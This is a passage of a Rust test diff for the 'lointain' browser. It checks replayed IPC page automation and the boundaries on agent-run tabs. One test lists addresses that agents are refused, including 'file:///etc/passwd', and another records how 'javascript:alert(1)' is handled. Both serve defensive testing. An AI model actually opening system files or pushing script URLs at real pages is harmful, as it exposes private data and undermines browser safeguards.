@@ -7,102 +7,1348 @@
 
 use std::cell::RefCell;
 use std::rc::Rc;
-use std::time::Duration;
+use std::sync::Arc;
+use std::sync::atomic::{AtomicBool, Ordering};
+use std::sync::mpsc::Receiver;
+use std::time::{Duration, Instant};
 
 use lointain::cli::HeadlessWorld;
-use lointain_core::cli::{IpcRequest, TabInfo};
+use lointain::ipc;
+use lointain::state::State;
+use lointain_core::cli::{FolderCmd, IpcRequest, IpcResponse, PAGE_TIMEOUT, RunToken, ScrollDir, TabInfo, WaitSpec};
+use lointain_core::{FolderId, TabId};
 use lointain_engine::seam::Replay;
 use lointain_engine::{Command, Event};
+use rune::Runtime;
+
+use crate::{app, settle};
+
+// ---- Shared test helpers ------------------------------------------------------------------------
 
 fn eval_result(value: serde_json::Value) -> String {
     serde_json::json!({ "result": { "type": "object", "value": value } }).to_string()
 }
 
-/// Core slice: proves `HeadlessWorld` compiles cross-platform and runs deterministically against
-/// `Replay` with fast scripted turns (`wait_ready`, `Goto`, `Click`, and `wait_cdp` timeout).
+fn cdp_calls(replay: &RefCell<Replay>) -> Vec<(u64, u64, String, serde_json::Value)> {
+    replay
+        .borrow()
+        .sent
+        .iter()
+        .filter_map(|c| match c {
+            Command::Cdp { id, tab, method, params } => {
+                let v = serde_json::from_str(params).unwrap_or(serde_json::Value::Null);
+                Some((*id, *tab, method.clone(), v))
+            }
+            _ => None,
+        })
+        .collect()
+}
+
+fn latest_cdp(replay: &RefCell<Replay>) -> (u64, u64, String, serde_json::Value) {
+    cdp_calls(replay).pop().expect("expected at least one CDP command")
+}
+
+fn deliver_cdp(rt: &mut Runtime<State>, replay: &RefCell<Replay>, id: u64, tab: u64, ok: bool, result: String) {
+    replay.borrow_mut().deliver(Event::CdpResult { id, tab, ok, result });
+    settle(rt);
+}
+
+fn send_live(rt: &mut Runtime<State>, req: IpcRequest) -> Receiver<IpcResponse> {
+    let out = RefCell::new(None);
+    rt.update(|s, tx| *out.borrow_mut() = Some(ipc::answer_later(s, tx, req).0));
+    settle(rt);
+    out.into_inner().unwrap()
+}
+
+fn open_live_tab(rt: &mut Runtime<State>, url: &str) -> u64 {
+    let rx = send_live(rt, IpcRequest::Open { url: url.into(), space: None, private: false, background: false });
+    let resp = rx.try_recv().expect("Open is synchronous on live app");
+    assert!(resp.ok, "{resp:?}");
+    resp.data.unwrap()["id"].as_u64().unwrap()
+}
+
+fn wait_for_reply(rt: &mut Runtime<State>, rx: &Receiver<IpcResponse>, max_wait: Duration) -> IpcResponse {
+    let end = Instant::now() + max_wait;
+    loop {
+        if let Ok(resp) = rx.try_recv() {
+            return resp;
+        }
+        assert!(Instant::now() < end, "timed out waiting for live IPC reply");
+        rt.frame(1.0 / 60.0);
+        std::thread::sleep(Duration::from_millis(5));
+    }
+}
+
+/// A bar task with a bound Space, run token, and one opened agent tab.
+struct TaskHarness {
+    rt: Runtime<State>,
+    replay: Rc<RefCell<Replay>>,
+    fid: FolderId,
+    token: RunToken,
+    tab: u64,
+}
+
+impl TaskHarness {
+    fn new() -> Self {
+        let (mut rt, replay) = app(vec![]);
+        let fid = RefCell::new(None);
+        rt.update(|s, tx| *fid.borrow_mut() = lointain::agent_task::ask(s, "Help me book a hall", tx.clock()));
+        let fid = fid.into_inner().unwrap();
+        let raw_token = rt.state.runs.start(fid, &[77; 32]);
+        let space = rt.state.b.folder_space(fid).unwrap();
+        rt.state.runs.bind_space(fid, space);
+        let token = RunToken::from(raw_token.as_str());
+        let rx = send_live(&mut rt, IpcRequest::AsAgent { token: token.clone(), req: Box::new(IpcRequest::Folder { cmd: FolderCmd::Open { url: "https://hall.example/".into() } }) });
+        let tab = rx.try_recv().unwrap().data.unwrap()["id"].as_u64().unwrap();
+        settle(&mut rt);
+        Self { rt, replay, fid, token, tab }
+    }
+
+    fn send_agent(&mut self, req: IpcRequest) -> Receiver<IpcResponse> {
+        let wrapped = IpcRequest::AsAgent { token: self.token.clone(), req: Box::new(req) };
+        send_live(&mut self.rt, wrapped)
+    }
+
+    fn send_agent_with_caller(&mut self, req: IpcRequest, gone: Arc<AtomicBool>) -> Receiver<IpcResponse> {
+        let out = RefCell::new(None);
+        let wrapped = IpcRequest::AsAgent { token: self.token.clone(), req: Box::new(req) };
+        self.rt.update(|s, tx| *out.borrow_mut() = Some(ipc::answer_later_for(s, tx, wrapped, gone)));
+        settle(&mut self.rt);
+        out.into_inner().unwrap()
+    }
+
+    fn reply_latest_eval(&mut self, value: serde_json::Value) {
+        let (id, tab, method, _) = latest_cdp(&self.replay);
+        assert_eq!(method, "Runtime.evaluate", "expected latest CDP to be Runtime.evaluate");
+        deliver_cdp(&mut self.rt, &self.replay, id, tab, true, eval_result(value));
+    }
+
+    fn answer_yes_no(&mut self, yes: bool) {
+        let id = self.rt.state.agent_rows.desk.on(self.fid).expect("open question on desk").id;
+        self.rt.state.agent_rows.desk.see(self.fid, true, 0);
+        let ok = RefCell::new(false);
+        self.rt.update(|s, tx| *ok.borrow_mut() = lointain::agent_rows::answer(s, self.fid, id, yes, tx.clock() + 60.0));
+        assert!(ok.into_inner());
+        settle(&mut self.rt);
+    }
+
+    fn answer_custom_words(&mut self, words: &str) {
+        let id = self.rt.state.agent_rows.desk.on(self.fid).expect("open question on desk").id;
+        self.rt.state.agent_rows.desk.see(self.fid, true, 0);
+        let ok = RefCell::new(false);
+        self.rt.update(|s, tx| *ok.borrow_mut() = lointain::agent_rows::answer_words(s, self.fid, id, words, tx.clock() + 60.0));
+        assert!(ok.into_inner());
+        settle(&mut self.rt);
+    }
+
+    fn session_cookies(&mut self, tab: u64, has_httponly: Option<bool>) {
+        let (req, url) = self
+            .replay
+            .borrow()
+            .sent
+            .iter()
+            .rev()
+            .find_map(|c| match c {
+                Command::HasSessionCookies { tab: t, url, req, .. } if *t == tab => Some((*req, url.clone())),
+                _ => None,
+            })
+            .expect("HasSessionCookies command sent");
+        let origin = lointain_core::agent_egress::origin_of(&url).unwrap_or_default();
+        self.replay.borrow_mut().deliver(Event::SessionCookies { req, origin, has_httponly });
+        settle(&mut self.rt);
+    }
+}
+
+/// Runs one headless IPC request while automatically answering CDP calls using `handler`.
+fn headless_run_cdp(
+    world: &mut HeadlessWorld,
+    engine: &mut dyn lointain_engine::Engine,
+    replay: &Rc<RefCell<Replay>>,
+    req: IpcRequest,
+    mut handler: impl FnMut(u64, u64, &str, &serde_json::Value) -> (bool, String),
+) -> (IpcResponse, bool) {
+    let mut seen = replay.borrow().sent.len();
+    let replay_ref = replay.clone();
+    world.handle_ipc(
+        engine,
+        &mut || {
+            let mut r = replay_ref.borrow_mut();
+            let batch: Vec<(u64, u64, String, serde_json::Value)> = r
+                .sent
+                .iter()
+                .skip(seen)
+                .filter_map(|c| match c {
+                    Command::Cdp { id, tab, method, params } => {
+                        Some((*id, *tab, method.clone(), serde_json::from_str(params).unwrap_or(serde_json::Value::Null)))
+                    }
+                    _ => None,
+                })
+                .collect();
+            seen = r.sent.len();
+            for (id, tab, method, params) in batch {
+                let (ok, res) = handler(id, tab, &method, &params);
+                r.deliver(Event::CdpResult { id, tab, ok, result: res });
+            }
+        },
+        req,
+    )
+}
+
+fn headless_goto_ok(world: &mut HeadlessWorld, engine: &mut dyn lointain_engine::Engine, replay: &Rc<RefCell<Replay>>, tab: Option<u64>, url: &str, title: &str) -> IpcResponse {
+    let mut delivered = false;
+    let replay_ref = replay.clone();
+    let title = title.to_string();
+    let (resp, quit) = world.handle_ipc(
+        engine,
+        &mut || {
+            if !delivered {
+                let target_tab = replay_ref.borrow().sent.iter().rev().find_map(|c| match c {
+                    Command::CreateTab { tab, .. } | Command::Navigate { tab, .. } => Some(*tab),
+                    _ => None,
+                });
+                if let Some(tid) = target_tab {
+                    delivered = true;
+                    let mut r = replay_ref.borrow_mut();
+                    r.deliver(Event::Loading { tab: tid, loading: true, back: false, forward: false, secure: true });
+                    r.deliver(Event::Title(tid, title.clone()));
+                    r.deliver(Event::Loading { tab: tid, loading: false, back: false, forward: false, secure: true });
+                }
+            }
+        },
+        IpcRequest::Goto { tab, url: url.into(), timeout_ms: 1000 },
+    );
+    assert!(!quit, "Goto must not quit daemon");
+    resp
+}
+
+// ---- Section A: Live page automation (`crates/app/src/ipc.rs`) ----------------------------------
+
 #[test]
-fn headless_world_core_slice_runs_deterministically_through_replay() {
-    let (mut engine, replay): (_, Rc<RefCell<Replay>>) = Replay::shared(vec![]);
+fn live_click_resolves_dispatches_mouse_events_and_reads_back_checkbox_state() {
+    let (mut rt, replay) = app(vec![]);
+    let tab = open_live_tab(&mut rt, "https://app.example/");
+
+    // 1. Standard non-checkbox click: resolve -> mouseMoved, mousePressed, mouseReleased.
+    let before = cdp_calls(&replay).len();
+    let rx = send_live(&mut rt, IpcRequest::Click { tab: Some(tab), target: "@e1".into() });
+    let (res_id, _, method, _) = latest_cdp(&replay);
+    assert_eq!(method, "Runtime.evaluate");
+    deliver_cdp(
+        &mut rt,
+        &replay,
+        res_id,
+        tab,
+        true,
+        eval_result(serde_json::json!({
+            "ok": true, "x": 42.5, "y": 88.0, "tag": "button", "text": "Save",
+            "done": false, "ticks": false, "was": null, "marked": true
+        })),
+    );
+    let sent = cdp_calls(&replay);
+    let mouse: Vec<&str> = sent[before + 1..].iter().map(|c| c.3["type"].as_str().unwrap_or("")).collect();
+    assert_eq!(mouse, ["mouseMoved", "mousePressed", "mouseReleased"]);
+    let (fin_id, _, _, _) = sent.last().unwrap().clone();
+    deliver_cdp(&mut rt, &replay, fin_id, tab, true, "{}".into());
+    let resp = rx.try_recv().expect("click finished");
+    assert!(resp.ok, "{resp:?}");
+    let d = resp.data.unwrap();
+    assert_eq!((d["clicked"].as_bool(), d["x"].as_f64(), d["y"].as_f64()), (Some(true), Some(42.5), Some(88.0)));
+    assert_eq!((d["tag"].as_str(), d["text"].as_str(), d["marked"].as_bool()), (Some("button"), Some("Save"), Some(true)));
+    assert!(d.get("checked").is_none(), "non-checkbox click omits checked");
+
+    // 2. `done: true` shortcut: script already clicked element -> sends Runtime.evaluate("true") instead of mouse events.
+    let before = cdp_calls(&replay).len();
+    let rx = send_live(&mut rt, IpcRequest::Click { tab: Some(tab), target: "@e2".into() });
+    let (res_id, _, _, _) = latest_cdp(&replay);
+    deliver_cdp(
+        &mut rt,
+        &replay,
+        res_id,
+        tab,
+        true,
+        eval_result(serde_json::json!({
+            "ok": true, "x": 10, "y": 20, "tag": "input", "text": "", "done": true, "ticks": false
+        })),
+    );
+    let after = cdp_calls(&replay);
+    assert_eq!(after.len(), before + 2, "only resolve + Runtime.evaluate(\"true\"), no mouse events");
+    assert_eq!(after.last().unwrap().2, "Runtime.evaluate");
+    assert_eq!(after.last().unwrap().3["expression"], "true");
+    deliver_cdp(&mut rt, &replay, after.last().unwrap().0, tab, true, eval_result(serde_json::json!(true)));
+    assert!(rx.try_recv().unwrap().ok);
+
+    // 3. Checkbox (`ticks: true`): post-click `state_js` readback populates `checked`.
+    let rx = send_live(&mut rt, IpcRequest::Click { tab: Some(tab), target: "@e3".into() });
+    let (res_id, _, _, _) = latest_cdp(&replay);
+    deliver_cdp(
+        &mut rt,
+        &replay,
+        res_id,
+        tab,
+        true,
+        eval_result(serde_json::json!({
+            "ok": true, "x": 5, "y": 6, "tag": "input", "text": "", "done": false, "ticks": true, "was": false, "marked": false
+        })),
+    );
+    let (fin_id, _, _, _) = latest_cdp(&replay);
+    deliver_cdp(&mut rt, &replay, fin_id, tab, true, "{}".into());
+    assert!(rx.try_recv().is_err(), "still waiting on post-click state_js readback");
+    let (state_id, _, method, _) = latest_cdp(&replay);
+    assert_eq!(method, "Runtime.evaluate");
+    deliver_cdp(&mut rt, &replay, state_id, tab, true, eval_result(serde_json::json!({ "ok": true, "checked": true, "value": "on" })));
+    let resp = rx.try_recv().expect("checkbox click answered after state readback");
+    assert!(resp.ok, "{resp:?}");
+    let d = resp.data.unwrap();
+    assert_eq!((d["was"].as_bool(), d["checked"].as_bool()), (Some(false), Some(true)));
+
+    // 4. Checkbox where post-click `state_js` fails (page navigated away): still succeeds with `checked` omitted.
+    let rx = send_live(&mut rt, IpcRequest::Click { tab: Some(tab), target: "@e3".into() });
+    let (res_id, _, _, _) = latest_cdp(&replay);
+    deliver_cdp(
+        &mut rt,
+        &replay,
+        res_id,
+        tab,
+        true,
+        eval_result(serde_json::json!({
+            "ok": true, "x": 5, "y": 6, "tag": "input", "text": "", "done": false, "ticks": true, "was": true, "marked": false
+        })),
+    );
+    let (fin_id, _, _, _) = latest_cdp(&replay);
+    deliver_cdp(&mut rt, &replay, fin_id, tab, true, "{}".into());
+    let (state_id, _, _, _) = latest_cdp(&replay);
+    deliver_cdp(&mut rt, &replay, state_id, tab, false, "execution context destroyed".into());
+    let resp = rx.try_recv().expect("still answers ok when state_js fails");
+    assert!(resp.ok && resp.data.unwrap().get("checked").is_none());
+
+    // 5. Resolve failure emits zero mouse events; ClickFinish CDP failure skips state_js and errors.
+    let before = cdp_calls(&replay).len();
+    let rx = send_live(&mut rt, IpcRequest::Click { tab: Some(tab), target: "@missing".into() });
+    let (res_id, _, _, _) = latest_cdp(&replay);
+    deliver_cdp(&mut rt, &replay, res_id, tab, true, eval_result(serde_json::json!({ "ok": false, "error": "element not found: @missing" })));
+    assert_eq!(cdp_calls(&replay).len(), before + 1, "no mouse events after resolve failure");
+    assert_eq!(rx.try_recv().unwrap().error.as_deref(), Some("element not found: @missing"));
+
+    let rx = send_live(&mut rt, IpcRequest::Click { tab: Some(tab), target: "@e3".into() });
+    let (res_id, _, _, _) = latest_cdp(&replay);
+    deliver_cdp(&mut rt, &replay, res_id, tab, true, eval_result(serde_json::json!({ "ok": true, "x": 1, "y": 2, "ticks": true })));
+    let (fin_id, _, _, _) = latest_cdp(&replay);
+    let count_at_fin = cdp_calls(&replay).len();
+    deliver_cdp(&mut rt, &replay, fin_id, tab, false, "mouse rejected".into());
+    assert_eq!(cdp_calls(&replay).len(), count_at_fin, "no state_js after ClickFinish CDP error");
+    assert_eq!(rx.try_recv().unwrap().error.as_deref(), Some("click failed: mouse rejected"));
+}
+
+#[test]
+fn live_type_focuses_inserts_reads_back_value_before_optional_enter() {
+    let (mut rt, replay) = app(vec![]);
+    let tab = open_live_tab(&mut rt, "https://app.example/form");
+
+    // 1. submit: false -> TypeFocus -> Input.insertText -> state_js -> reply with value, NO Enter.
+    let before = cdp_calls(&replay).len();
+    let rx = send_live(&mut rt, IpcRequest::Type { tab: Some(tab), target: "#q".into(), text: "hello".into(), clear: true, submit: false });
+    let (focus_id, _, _, _) = latest_cdp(&replay);
+    deliver_cdp(&mut rt, &replay, focus_id, tab, true, eval_result(serde_json::json!({ "ok": true, "tag": "input" })));
+    let (ins_id, _, method, params) = latest_cdp(&replay);
+    assert_eq!((method.as_str(), params["text"].as_str()), ("Input.insertText", Some("hello")));
+    deliver_cdp(&mut rt, &replay, ins_id, tab, true, "{}".into());
+    let (state_id, _, method, _) = latest_cdp(&replay);
+    assert_eq!(method, "Runtime.evaluate");
+    deliver_cdp(&mut rt, &replay, state_id, tab, true, eval_result(serde_json::json!({ "ok": true, "value": "hello" })));
+    let resp = rx.try_recv().expect("type answered");
+    assert!(resp.ok, "{resp:?}");
+    let d = resp.data.unwrap();
+    assert_eq!((d["typed"].as_bool(), d["tag"].as_str(), d["value"].as_str()), (Some(true), Some("input"), Some("hello")));
+    assert_eq!(cdp_calls(&replay).len(), before + 3, "no Enter key events when submit=false");
+
+    // 2. submit: true -> state_js runs BEFORE Enter (keyDown + keyUp), and reply carries pre-Enter value.
+    let before = cdp_calls(&replay).len();
+    let rx = send_live(&mut rt, IpcRequest::Type { tab: Some(tab), target: "#q".into(), text: "search".into(), clear: false, submit: true });
+    let (focus_id, _, _, _) = latest_cdp(&replay);
+    deliver_cdp(&mut rt, &replay, focus_id, tab, true, eval_result(serde_json::json!({ "ok": true, "tag": "input" })));
+    let (ins_id, _, method, _) = latest_cdp(&replay);
+    assert_eq!(method, "Input.insertText");
+    deliver_cdp(&mut rt, &replay, ins_id, tab, true, "{}".into());
+    let (state_id, _, method, _) = latest_cdp(&replay);
+    assert_eq!(method, "Runtime.evaluate", "state_js must run before Enter");
+    deliver_cdp(&mut rt, &replay, state_id, tab, true, eval_result(serde_json::json!({ "ok": true, "value": "oldsearch" })));
+    assert!(rx.try_recv().is_err(), "still waiting on Enter TypeFinish");
+    let after_enter = cdp_calls(&replay);
+    let methods: Vec<&str> = after_enter[before..].iter().map(|c| c.2.as_str()).collect();
+    assert_eq!(methods, ["Runtime.evaluate", "Input.insertText", "Runtime.evaluate", "Input.dispatchKeyEvent", "Input.dispatchKeyEvent"]);
+    assert_eq!(after_enter[before + 3].3["type"], "keyDown");
+    assert_eq!(after_enter[before + 4].3["type"], "keyUp");
+    assert_eq!(after_enter[before + 4].3["key"], "Enter");
+    deliver_cdp(&mut rt, &replay, after_enter.last().unwrap().0, tab, true, "{}".into());
+    let resp = rx.try_recv().expect("type+submit answered");
+    assert!(resp.ok, "{resp:?}");
+    assert_eq!(resp.data.unwrap()["value"], "oldsearch");
+
+    // 3. state_js failure with submit: true still presses Enter and omits `value`.
+    let rx = send_live(&mut rt, IpcRequest::Type { tab: Some(tab), target: "#q".into(), text: "x".into(), clear: true, submit: true });
+    let (focus_id, _, _, _) = latest_cdp(&replay);
+    deliver_cdp(&mut rt, &replay, focus_id, tab, true, eval_result(serde_json::json!({ "ok": true })));
+    let (ins_id, _, _, _) = latest_cdp(&replay);
+    deliver_cdp(&mut rt, &replay, ins_id, tab, true, "{}".into());
+    let (state_id, _, _, _) = latest_cdp(&replay);
+    deliver_cdp(&mut rt, &replay, state_id, tab, false, "context gone".into());
+    let (enter_id, _, method, _) = latest_cdp(&replay);
+    assert_eq!(method, "Input.dispatchKeyEvent");
+    deliver_cdp(&mut rt, &replay, enter_id, tab, true, "{}".into());
+    let resp = rx.try_recv().unwrap();
+    let d = resp.data.unwrap();
+    assert!(resp.ok && d.get("value").is_none() && d["tag"] == "");
+
+    // 4. Error propagation: TypeFocus error, TypeInsert CDP error, TypeFinish CDP error.
+    let before = cdp_calls(&replay).len();
+    let rx = send_live(&mut rt, IpcRequest::Type { tab: Some(tab), target: "#ro".into(), text: "x".into(), clear: true, submit: false });
+    let (focus_id, _, _, _) = latest_cdp(&replay);
+    deliver_cdp(&mut rt, &replay, focus_id, tab, true, eval_result(serde_json::json!({ "ok": false, "error": "that field is read-only or disabled" })));
+    assert_eq!(cdp_calls(&replay).len(), before + 1);
+    assert_eq!(rx.try_recv().unwrap().error.as_deref(), Some("that field is read-only or disabled"));
+
+    let rx = send_live(&mut rt, IpcRequest::Type { tab: Some(tab), target: "#q".into(), text: "x".into(), clear: true, submit: true });
+    let (focus_id, _, _, _) = latest_cdp(&replay);
+    deliver_cdp(&mut rt, &replay, focus_id, tab, true, eval_result(serde_json::json!({ "ok": true, "tag": "input" })));
+    let (ins_id, _, _, _) = latest_cdp(&replay);
+    let count = cdp_calls(&replay).len();
+    deliver_cdp(&mut rt, &replay, ins_id, tab, false, "insert failed".into());
+    assert_eq!(cdp_calls(&replay).len(), count, "no state_js or Enter after insertText CDP failure");
+    assert_eq!(rx.try_recv().unwrap().error.as_deref(), Some("type failed: insert failed"));
+
+    let rx = send_live(&mut rt, IpcRequest::Type { tab: Some(tab), target: "#q".into(), text: "x".into(), clear: true, submit: true });
+    let (focus_id, _, _, _) = latest_cdp(&replay);
+    deliver_cdp(&mut rt, &replay, focus_id, tab, true, eval_result(serde_json::json!({ "ok": true, "tag": "input" })));
+    let (ins_id, _, _, _) = latest_cdp(&replay);
+    deliver_cdp(&mut rt, &replay, ins_id, tab, true, "{}".into());
+    let (state_id, _, _, _) = latest_cdp(&replay);
+    deliver_cdp(&mut rt, &replay, state_id, tab, true, eval_result(serde_json::json!({ "ok": true, "value": "x" })));
+    let (enter_id, _, _, _) = latest_cdp(&replay);
+    deliver_cdp(&mut rt, &replay, enter_id, tab, false, "enter failed".into());
+    assert_eq!(rx.try_recv().unwrap().error.as_deref(), Some("type failed: enter failed"));
+}
+
+#[test]
+fn live_press_dispatches_key_down_and_up_and_rejects_invalid_combos() {
+    let (mut rt, replay) = app(vec![]);
+    let tab = open_live_tab(&mut rt, "https://app.example/");
+
+    // Invalid key combo fails immediately with zero CDP commands.
+    let before = cdp_calls(&replay).len();
+    let rx = send_live(&mut rt, IpcRequest::Press { tab: Some(tab), key: "hyper+enter".into() });
+    let err = rx.try_recv().expect("invalid combo fails synchronously");
+    assert!(!err.ok && err.error.unwrap().contains("unknown key modifier"));
+    assert_eq!(cdp_calls(&replay).len(), before);
+
+    // Valid combo dispatches keyDown + keyUp with modifiers & key details.
+    let rx = send_live(&mut rt, IpcRequest::Press { tab: Some(tab), key: "ctrl+shift+k".into() });
+    let calls = cdp_calls(&replay);
+    assert_eq!(calls.len(), before + 2);
+    assert_eq!((calls[before].3["type"].as_str(), calls[before].3["modifiers"].as_u64(), calls[before].3["code"].as_str()), (Some("keyDown"), Some(10), Some("KeyK")));
+    assert_eq!(calls[before + 1].3["type"].as_str(), Some("keyUp"));
+    deliver_cdp(&mut rt, &replay, calls[before + 1].0, tab, true, "{}".into());
+    let ok = rx.try_recv().unwrap();
+    assert!(ok.ok && ok.data.unwrap()["pressed"] == "ctrl+shift+k");
+
+    // CDP failure on keyUp returns "press failed: ...".
+    let rx = send_live(&mut rt, IpcRequest::Press { tab: Some(tab), key: "Escape".into() });
+    let (up_id, _, _, _) = latest_cdp(&replay);
+    deliver_cdp(&mut rt, &replay, up_id, tab, false, "target closed".into());
+    assert_eq!(rx.try_recv().unwrap().error.as_deref(), Some("press failed: target closed"));
+}
+
+#[test]
+fn live_goto_url_resolution_loading_gating_and_errors() {
+    let (mut rt, replay) = app(vec![]);
+
+    // Nonexistent explicit tab fails synchronously.
+    let rx = send_live(&mut rt, IpcRequest::Goto { tab: Some(999), url: "example.com".into(), timeout_ms: 1000 });
+    assert_eq!(rx.try_recv().unwrap().error.as_deref(), Some("tab 999 not found"));
+
+    // Goto { tab: None } resolves bare host -> https:// and ignores premature Loading{false} before saw_loading & 150ms.
+    let rx = send_live(&mut rt, IpcRequest::Goto { tab: None, url: "example.com".into(), timeout_ms: 2000 });
+    let active = rt.state.b.current().active.unwrap().0;
+    assert_eq!(rt.state.b.tab(TabId(active)).unwrap().url, "https://example.com");
+    replay.borrow_mut().deliver(Event::Loading { tab: active, loading: false, back: false, forward: false, secure: true });
+    settle(&mut rt);
+    assert!(rx.try_recv().is_err(), "premature loading=false before saw_loading and 150ms must not finish Goto");
+    replay.borrow_mut().deliver(Event::Loading { tab: active, loading: true, back: false, forward: false, secure: true });
+    settle(&mut rt);
+    assert!(rx.try_recv().is_err());
+    replay.borrow_mut().deliver(Event::Title(active, "Loaded".into()));
+    replay.borrow_mut().deliver(Event::Loading { tab: active, loading: false, back: false, forward: false, secure: true });
+    settle(&mut rt);
+    let resp = rx.try_recv().expect("Goto finishes on loading=false after saw_loading");
+    let info: TabInfo = serde_json::from_value(resp.data.unwrap()).unwrap();
+    // Note (drift pinned for D2): `State::on_engine` invokes `ipc::on_loading` BEFORE updating
+    // `tab.loading = false`, so live `Goto` returns `loading: true` even after the load finished
+    // (whereas `HeadlessWorld::drain` updates `tab.loading = false` before `wait_load` returns).
+    assert_eq!((info.id, info.title.as_str(), info.loading), (active, "Loaded", true));
+    assert!(!rt.state.b.tab(TabId(active)).unwrap().loading, "tab state itself becomes loading=false after on_loading");
+
+    // Fast cached load without loading=true: loading=false after >150ms finishes Goto.
+    let rx = send_live(&mut rt, IpcRequest::Goto { tab: Some(active), url: "rust lang".into(), timeout_ms: 2000 });
+    let nav_url = replay.borrow().sent.iter().rev().find_map(|c| match c { Command::Navigate { url, .. } => Some(url.clone()), _ => None }).unwrap();
+    assert!(nav_url.contains("rust") && nav_url.contains("lang"), "search query resolved: {nav_url}");
+    std::thread::sleep(Duration::from_millis(165));
+    replay.borrow_mut().deliver(Event::Loading { tab: active, loading: false, back: false, forward: false, secure: true });
+    settle(&mut rt);
+    assert!(rx.try_recv().expect("Goto finishes after 150ms elapsed without saw_loading").ok);
+
+    // Agent Goto navigates out of view (keeps person's active tab) and rejects non-web URLs.
+    let made = send_live(&mut rt, IpcRequest::Folder { cmd: FolderCmd::New { name: "Agent".into(), agent: Some("claude".into()), space: None, kept: false } })
+        .try_recv()
+        .unwrap();
+    let token = RunToken::from(made.data.unwrap()["token"].as_str().unwrap());
+    let agent_tab = send_live(&mut rt, IpcRequest::AsAgent { token: token.clone(), req: Box::new(IpcRequest::Folder { cmd: FolderCmd::Open { url: "https://a.example/".into() } }) })
+        .try_recv()
+        .unwrap()
+        .data
+        .unwrap()["id"]
+        .as_u64()
+        .unwrap();
+    assert_eq!(rt.state.b.current().active, Some(TabId(active)));
+    for bad in ["lointain://settings", "file:///etc/passwd", "chrome://extensions"] {
+        let resp = send_live(&mut rt, IpcRequest::AsAgent { token: token.clone(), req: Box::new(IpcRequest::Goto { tab: Some(agent_tab), url: bad.into(), timeout_ms: 1000 }) })
+            .try_recv()
+            .unwrap();
+        assert_eq!(resp.error.as_deref(), Some(lointain_core::agent_run::AGENT_ADDRESSES), "{bad}");
+    }
+    // Note (for D3): `ipc.rs` runs `resolve_url` before `may_visit`, so schemes `url::interpret`
+    // does not treat as URLs (like `javascript:alert(1)`) become search queries (`https://...`)
+    // instead of failing `may_visit` (whereas `mcp::parse_call` rejects them upfront).
+    assert!(ipc::resolve_url("javascript:alert(1)", &rt.state.config().search.url).starts_with("https://"));
+    let rx = send_live(&mut rt, IpcRequest::AsAgent { token, req: Box::new(IpcRequest::Goto { tab: Some(agent_tab), url: "https://b.example/".into(), timeout_ms: 2000 }) });
+    assert_eq!(rt.state.b.current().active, Some(TabId(active)), "agent Goto must not steal the person's active tab");
+    replay.borrow_mut().deliver(Event::Loading { tab: agent_tab, loading: true, back: false, forward: false, secure: true });
+    replay.borrow_mut().deliver(Event::Loading { tab: agent_tab, loading: false, back: false, forward: false, secure: true });
+    settle(&mut rt);
+    assert!(rx.try_recv().unwrap().ok);
+}
+
+#[test]
+fn live_wait_polls_conditions_handles_ms_and_times_out_with_page_timeout() {
+    let (mut rt, replay) = app(vec![]);
+    let tab = open_live_tab(&mut rt, "https://app.example/");
+
+    // 1. WaitSpec::Ms emits zero CDP commands and resolves with { waited_ms }.
+    let before = cdp_calls(&replay).len();
+    let rx = send_live(&mut rt, IpcRequest::Wait { tab: Some(tab), spec: WaitSpec::Ms { ms: 20 }, timeout_ms: 500 });
+    let resp = wait_for_reply(&mut rt, &rx, Duration::from_secs(2));
+    assert!(resp.ok && resp.data.unwrap()["waited_ms"] == 20);
+    assert_eq!(cdp_calls(&replay).len(), before, "WaitSpec::Ms must not send CDP");
+
+    // 2. Condition polling: false -> waits 100ms -> polls again -> true -> { matched: true, spec }.
+    for spec in [
+        WaitSpec::Selector { selector: "#ready".into() },
+        WaitSpec::Text { text: "Welcome".into() },
+        WaitSpec::Url { contains: "/done".into() },
+    ] {
+        let rx = send_live(&mut rt, IpcRequest::Wait { tab: Some(tab), spec: spec.clone(), timeout_ms: 2000 });
+        let (first_id, _, _, _) = latest_cdp(&replay);
+        deliver_cdp(&mut rt, &replay, first_id, tab, true, eval_result(serde_json::json!(false)));
+        assert!(rx.try_recv().is_err(), "false poll must keep waiting");
+        let end = Instant::now() + Duration::from_secs(1);
+        let second_id = loop {
+            rt.frame(1.0 / 60.0);
+            let (id, _, _, _) = latest_cdp(&replay);
+            if id != first_id {
+                break id;
+            }
+            assert!(Instant::now() < end, "second WaitPoll CDP never sent");
+            std::thread::sleep(Duration::from_millis(10));
+        };
+        deliver_cdp(&mut rt, &replay, second_id, tab, true, eval_result(serde_json::json!(true)));
+        let resp = rx.try_recv().expect("matched on second poll");
+        assert!(resp.ok && resp.data.as_ref().unwrap()["matched"] == true);
+        assert_eq!(resp.data.unwrap()["spec"], serde_json::to_value(&spec).unwrap());
+    }
+
+    // 3. Timeout clamps at 500ms minimum and returns PAGE_TIMEOUT.
+    let rx = send_live(&mut rt, IpcRequest::Wait { tab: Some(tab), spec: WaitSpec::Selector { selector: "#never".into() }, timeout_ms: 100 });
+    let resp = wait_for_reply(&mut rt, &rx, Duration::from_secs(2));
+    assert!(!resp.ok && resp.error.as_deref() == Some(PAGE_TIMEOUT), "{resp:?}");
+}
+
+#[test]
+fn live_eval_snapshot_text_scroll_screenshot_and_target_tab_guards() {
+    let (mut rt, replay) = app(vec![]);
+
+    // No active tab -> "no active tab".
+    let resp = send_live(&mut rt, IpcRequest::Eval { tab: None, expr: "1".into() }).try_recv().unwrap();
+    assert_eq!(resp.error.as_deref(), Some("no active tab"));
+    // Nonexistent explicit tab -> "tab 999 not found".
+    let resp = send_live(&mut rt, IpcRequest::Snapshot { tab: Some(999), interactive_only: false }).try_recv().unwrap();
+    assert_eq!(resp.error.as_deref(), Some("tab 999 not found"));
+
+    // Native lointain://settings and lointain://history tabs refuse page automation.
+    let settings_tab = open_live_tab(&mut rt, "lointain://settings");
+    let resp = send_live(&mut rt, IpcRequest::Text { tab: Some(settings_tab), selector: None }).try_recv().unwrap();
+    assert_eq!(resp.error.as_deref(), Some("cannot run page automation on native lointain://settings tab"));
+    let history_tab = open_live_tab(&mut rt, "lointain://history");
+    let resp = send_live(&mut rt, IpcRequest::Screenshot { tab: Some(history_tab), full_page: false }).try_recv().unwrap();
+    assert_eq!(resp.error.as_deref(), Some("cannot run page automation on native lointain://history tab"));
+
+    let tab = open_live_tab(&mut rt, "https://app.example/");
+
+    // Eval: value, undefined -> null, JS exception.
+    let rx = send_live(&mut rt, IpcRequest::Eval { tab: Some(tab), expr: "2+2".into() });
